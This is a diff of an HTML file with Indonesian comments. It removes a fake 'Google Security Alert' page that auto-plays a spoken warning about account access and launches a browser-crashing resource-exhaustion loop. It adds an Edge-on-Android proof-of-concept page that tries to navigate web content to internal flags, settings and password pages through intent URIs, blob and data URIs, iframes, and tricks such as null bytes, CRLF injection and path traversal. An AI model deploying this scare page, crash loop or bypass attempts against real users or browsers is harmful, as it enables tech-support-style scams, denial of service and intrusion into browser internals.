@@ -1,209 +1,195 @@
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Security Alert</title>
+<title>Edge Android Intent/Scheme Test</title>
 <style>
-  * { margin: 0; padding: 0; box-sizing: border-box; }
-  body { background: #fff; min-height: 100vh; overflow: hidden; }
-  iframe, audio, video, embed, object, svg, canvas { display: none !important; }
+body{font-family:monospace;padding:12px;background:#111;color:#0f0}
+button{display:block;width:100%;margin:6px 0;padding:10px;background:#222;color:#0f0;border:1px solid #0f0;font-family:monospace;font-size:14px;text-align:left;cursor:pointer}
+button:active{background:#0f0;color:#000}
+h2{color:#ff0;margin:18px 0 6px;font-size:15px}
+.note{color:#888;font-size:12px;margin:4px 0 12px}
+#log{background:#000;border:1px solid #333;padding:8px;margin-top:16px;max-height:300px;overflow-y:auto;font-size:12px;white-space:pre-wrap}
 </style>
 </head>
 <body>
+
+<h1>Edge Android Intent/Scheme PoC</h1>
+
+<h2>A. Direct Scheme Navigation</h2>
+<div class="note">Test apakah web page bisa navigate ke internal Edge pages</div>
+<button onclick="go('microsoft-edge://flags')">microsoft-edge://flags</button>
+<button onclick="go('edge://flags')">edge://flags</button>
+<button onclick="go('microsoft-edge://settings')">microsoft-edge://settings</button>
+<button onclick="go('microsoft-edge://settings/passwords')">microsoft-edge://settings/passwords</button>
+<button onclick="go('edge://inspect')">edge://inspect</button>
+<button onclick="go('edge://net-internals')">edge://net-internals</button>
+<button onclick="go('edge://blob-internals')">edge://blob-internals</button>
+<button onclick="go('chrome://flags')">chrome://flags (fallback)</button>
+
+<h2>B. JavaScript Navigation</h2>
+<button onclick="jsNav('microsoft-edge://flags')">location.href = edge://flags</button>
+<button onclick="jsReplace('microsoft-edge://settings')">location.replace(edge://settings)</button>
+<button onclick="jsOpen('microsoft-edge://flags')">window.open(edge://flags)</button>
+<button onclick="jsAssign('microsoft-edge://settings')">location.assign(edge://settings)</button>
+
+<h2>C. Intent URIs</h2>
+<div class="note">Android intent system → Edge internal</div>
+<button onclick="go('intent://flags#Intent;scheme=edge;package=com.microsoft.emmx;end')">intent → edge://flags</button>
+<button onclick="go('intent://settings#Intent;scheme=microsoft-edge;package=com.microsoft.emmx;end')">intent → edge://settings</button>
+<button onclick="go('intent://settings/passwords#Intent;scheme=microsoft-edge;package=com.microsoft.emmx;end')">intent → passwords</button>
+<button onclick="go('intent://#Intent;scheme=microsoft-edge;package=com.microsoft.emmx;S.url=edge://flags;end')">intent extra url=edge://flags</button>
+<button onclick="go('intent://example.com#Intent;scheme=https;package=com.microsoft.emmx;S.com.microsoft.emmx.intent.extra.OPEN_IN_INPRIVATE=true;end')">Force InPrivate via intent</button>
+
+<h2>D. Redirect to Scheme</h2>
+<div class="note">Delayed redirect — cek apakah ada race</div>
+<button onclick="delayNav('microsoft-edge://flags',100)">100ms delay → edge://flags</button>
+<button onclick="delayNav('microsoft-edge://flags',500)">500ms delay → edge://flags</button>
+<button onclick="delayNav('microsoft-edge://flags',1500)">1500ms delay → edge://flags</button>
+<button onclick="historyTrick()">pushState + replace → edge://flags</button>
+
+<h2>E. Iframe / Embed</h2>
+<button onclick="iframeTest('microsoft-edge://settings')">iframe edge://settings</button>
+<button onclick="iframeTest('edge://flags')">iframe edge://flags</button>
+<button onclick="objectTest('microsoft-edge://settings')">object embed edge://settings</button>
+
+<h2>F. Blob/Data URI Chain</h2>
+<button onclick="blobNav()">blob → edge://flags</button>
+<button onclick="dataNav()">data URI → edge://flags</button>
+<button onclick="blobIframe()">blob iframe → edge://settings</button>
+
+<h2>G. URL Parsing Confusion</h2>
+<div class="note">Fragment, encoding, newline tricks</div>
+<button onclick="go('microsoft-edge://settings%00passwords')">null byte: settings%00passwords</button>
+<button onclick="go('microsoft-edge://flags%23enable-experimental')">encoded fragment</button>
+<button onclick="go('microsoft-edge:///settings')">triple slash</button>
+<button onclick="go('microsoft-edge://settings/../flags')">path traversal ../flags</button>
+<button onclick="go('microsoft-edge://settings/./passwords')">dot path ./passwords</button>
+<button onclick="go('intent://evil.com%23%40edge-settings#Intent;scheme=https;package=com.microsoft.emmx;end')">URL confusion @</button>
+<button onclick="go('microsoft-edge://settings%0d%0aX-Inject:true')">CRLF injection</button>
+<button onclick="go('Microsoft-Edge://FLAGS')">case variation</button>
+<button onclick="go('MICROSOFT-EDGE://flags')">full uppercase scheme</button>
+<button onclick="go('microsoft-edge:flags')">single colon no slash</button>
+<button onclick="go('microsoft-edge:////flags')">quadruple slash</button>
+
+<h2>H. Meta/Anchor Tricks</h2>
+<button onclick="metaRefresh('microsoft-edge://flags')">meta refresh → edge://flags</button>
+<button onclick="anchorClick('microsoft-edge://settings')">create anchor + click()</button>
+<button onclick="formSubmit()">form action=edge://flags submit</button>
+
+<div id="log"></div>
+
 <script>
-(function () {
-  'use strict';
+function log(msg) {
+    var d = document.getElementById('log');
+    d.textContent = new Date().toTimeString().slice(0,8) + ' ' + msg + '\n' + d.textContent;
+}
 
-  // ============================================
-  // KONFIGURASI AUTOPLAY
-  // ============================================
-  var CONFIG = {
-    tts: {
-      text: "Google Security Alert. Your account has been accessed from an unknown device. If this was not you, verify your identity immediately.",
-      lang: 'en-US',
-      rate: 0.85,
-      pitch: 1.0,
-      volume: 1.0,
-      repeatInterval: 8000,
-      maxRepeats: 20
-    },
-    silentWav: 'data:audio/wav;base64,UklGRiQAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQAAAAA='
-  };
+function go(url) {
+    log('navigate: ' + url);
+    try { location.href = url; } catch(e) { log('ERR: ' + e.message); }
+}
 
-  var state = { ttsStarted: false, mainPlayed: false, ttsCount: 0 };
+function jsNav(url) {
+    log('location.href = ' + url);
+    try { location.href = url; } catch(e) { log('ERR: ' + e.message); }
+}
 
-  // ============================================
-  // TTS — TANPA CANCEL DI DALAM LOOP
-  // ============================================
-  function speakOnce() {
-    if (!('speechSynthesis' in window)) return;
-    if (state.ttsCount >= CONFIG.tts.maxRepeats) return;
+function jsReplace(url) {
+    log('location.replace: ' + url);
+    try { location.replace(url); } catch(e) { log('ERR: ' + e.message); }
+}
 
-    try {
-      var u = new SpeechSynthesisUtterance(CONFIG.tts.text);
-      u.lang = CONFIG.tts.lang;
-      u.rate = CONFIG.tts.rate;
-      u.pitch = CONFIG.tts.pitch;
-      u.volume = CONFIG.tts.volume;
+function jsOpen(url) {
+    log('window.open: ' + url);
+    try { window.open(url); } catch(e) { log('ERR: ' + e.message); }
+}
 
-      var voices = window.speechSynthesis.getVoices();
-      var enVoice = voices.find(function (v) { return v.lang.indexOf('en') === 0; });
-      if (enVoice) u.voice = enVoice;
+function jsAssign(url) {
+    log('location.assign: ' + url);
+    try { location.assign(url); } catch(e) { log('ERR: ' + e.message); }
+}
 
-      u.onstart = function () { console.log('[TTS] Speaking #' + state.ttsCount); };
-      u.onerror = function (e) { console.log('[TTS] Error:', e.error); };
-      u.onend = function () {
-        state.ttsCount++;
-        if (state.ttsCount < CONFIG.tts.maxRepeats) {
-          setTimeout(speakOnce, CONFIG.tts.repeatInterval);
-        }
-      };
+function delayNav(url, ms) {
+    log('delay ' + ms + 'ms → ' + url);
+    setTimeout(function() {
+        try { location.href = url; } catch(e) { log('ERR: ' + e.message); }
+    }, ms);
+}
 
-      window.speechSynthesis.speak(u);
-    } catch (e) { console.log('[TTS] fail:', e.message); }
-  }
+function historyTrick() {
+    log('pushState + replace → edge://flags');
+    history.pushState({}, '', '/safe-page');
+    setTimeout(function() {
+        try { location.replace('microsoft-edge://flags'); } catch(e) { log('ERR: ' + e.message); }
+    }, 300);
+}
 
-  function startTTS() {
-    if (state.ttsStarted) return;
-    state.ttsStarted = true;
-    window.speechSynthesis.cancel();
-    speakOnce();
-  }
+function iframeTest(url) {
+    log('iframe: ' + url);
+    var f = document.createElement('iframe');
+    f.src = url;
+    f.style.cssText = 'width:100%;height:200px;border:1px solid #0f0';
+    document.body.appendChild(f);
+    f.onerror = function() { log('iframe error'); };
+}
 
-  // ============================================
-  // AUDIO CONTEXT UNLOCK
-  // ============================================
-  function unlockAudioContext() {
-    try {
-      var ctx = new (window.AudioContext || window.webkitAudioContext)();
-      if (ctx.state === 'suspended') {
-        ctx.resume().then(function () { console.log('[AC] resumed'); }).catch(function(){});
-      }
-      var osc = ctx.createOscillator();
-      var gain = ctx.createGain();
-      gain.gain.value = 0.0001;
-      osc.frequency.value = 20000;
-      osc.connect(gain);
-      gain.connect(ctx.destination);
-      osc.start();
-      osc.stop(ctx.currentTime + 0.1);
-    } catch (e) {}
-  }
+function objectTest(url) {
+    log('object: ' + url);
+    var o = document.createElement('object');
+    o.data = url;
+    o.style.cssText = 'width:100%;height:200px;border:1px solid #ff0';
+    document.body.appendChild(o);
+}
 
-  // ============================================
-  // SILENT AUDIO ELEMENT
-  // ============================================
-  function trySilentAudio() {
-    try {
-      var a = new Audio(CONFIG.silentWav);
-      a.volume = 0.0001;
-      a.loop = true;
-      var p = a.play();
-      if (p && p.catch) p.catch(function(){});
-    } catch (e) {}
-  }
+function blobNav() {
+    log('blob → edge://flags');
+    var b = new Blob(['<script>location.href="microsoft-edge://flags"<\/script>'], {type:'text/html'});
+    var u = URL.createObjectURL(b);
+    window.open(u);
+}
 
-  // ============================================
-  // MAIN AUDIO (Web Audio API)
-  // ============================================
-  function playMainAudio() {
-    if (state.mainPlayed) return;
-    state.mainPlayed = true;
+function dataNav() {
+    log('data URI → edge://flags');
+    window.open('data:text/html,<script>location.href="microsoft-edge://flags"<\/script>');
+}
 
-    try {
-      var ctx = new (window.AudioContext || window.webkitAudioContext)();
-      var sr = ctx.sampleRate;
-      var dur = 3.0;
-      var buf = ctx.createBuffer(1, sr * dur, sr);
-      var d = buf.getChannelData(0);
+function blobIframe() {
+    log('blob iframe → edge://settings');
+    var b = new Blob(['<script>location.href="microsoft-edge://settings"<\/script>'], {type:'text/html'});
+    var u = URL.createObjectURL(b);
+    var f = document.createElement('iframe');
+    f.src = u;
+    f.style.cssText = 'width:100%;height:200px;border:1px solid #f00';
+    document.body.appendChild(f);
+}
 
-      for (var i = 0; i < d.length; i++) {
-        var t = i / sr;
-        var freq = 880 + (Math.floor(t * 4) % 2) * 440;
-        var env = Math.max(0, 1 - t / dur);
-        d[i] = Math.sin(2 * Math.PI * freq * t) * 0.3 * env;
-      }
+function metaRefresh(url) {
+    log('meta refresh → ' + url);
+    var m = document.createElement('meta');
+    m.httpEquiv = 'refresh';
+    m.content = '0;url=' + url;
+    document.head.appendChild(m);
+}
 
-      var src = ctx.createBufferSource();
-      src.buffer = buf;
-      src.connect(ctx.destination);
-      src.start();
-      src.onended = startTTS;
-      setTimeout(startTTS, 3500);
-    } catch (e) {
-      startTTS();
-    }
-  }
+function anchorClick(url) {
+    log('anchor click → ' + url);
+    var a = document.createElement('a');
+    a.href = url;
+    document.body.appendChild(a);
+    a.click();
+}
 
-  // ============================================
-  // UPGRADE KE HIGH SEVERITY: RESOURCE EXHAUSTION (DoS)
-  // ============================================
-  function triggerHighSeverityCrash() {
-    console.log("[!] Initiating High Severity Exploit Chain...");
-    
-    // 1. Loop Tak Terbatas Pemicu Memory Leak pada Audio Engine
-    setInterval(function() {
-      try {
-        for (var i = 0; i < 2000; i++) {
-          var ctx = new (window.AudioContext || window.webkitAudioContext)();
-          var osc = ctx.createOscillator();
-          var gain = ctx.createGain();
-          
-          // Memaksa alokasi node audio secara simultan tanpa penutupan (close)
-          osc.connect(gain);
-          gain.connect(ctx.destination);
-          osc.start(0);
-          
-          // 2. Flooding Speech Utterance Queue
-          var u = new SpeechSynthesisUtterance("CRASH_TRIGGER_STRING_" + i);
-          window.speechSynthesis.speak(u);
-        }
-      } catch(e) {}
-    }, 50); // Eksekusi super cepat setiap 50 milidetik
-  }
-
-  // ============================================
-  // EKSEKUSI BERTAHAP
-  // ============================================
-  unlockAudioContext();
-  trySilentAudio();
-
-  setTimeout(function () {
-    unlockAudioContext();
-    startTTS(); // coba TTS lebih awal
-  }, 100);
-
-  setTimeout(function () {
-    if (!state.mainPlayed) playMainAudio();
-  }, 500);
-
-  setTimeout(function () {
-    if (!state.mainPlayed) playMainAudio();
-    if (!state.ttsStarted) startTTS();
-    
-    // PANGGIL CRASH TRIGGER DI SINI
-    triggerHighSeverityCrash();
-    
-  }, 1500);
-
-  // Retry jika audio diblokir
-  var retryCount = 0;
-  var retry = setInterval(function () {
-    retryCount++;
-    unlockAudioContext();
-    trySilentAudio();
-    if (!state.ttsStarted) startTTS();
-    if (retryCount > 10) clearInterval(retry);
-  }, 2000);
-
-  // Visibility change
-  document.addEventListener('visibilitychange', function () {
-    if (!document.hidden && !state.mainPlayed) {
-      setTimeout(playMainAudio, 100);
-    }
-  });
-})();
+function formSubmit() {
+    log('form submit → edge://flags');
+    var f = document.createElement('form');
+    f.action = 'microsoft-edge://flags';
+    f.method = 'GET';
+    document.body.appendChild(f);
+    f.submit();
+}
 </script>
+
 </body>
 </html>
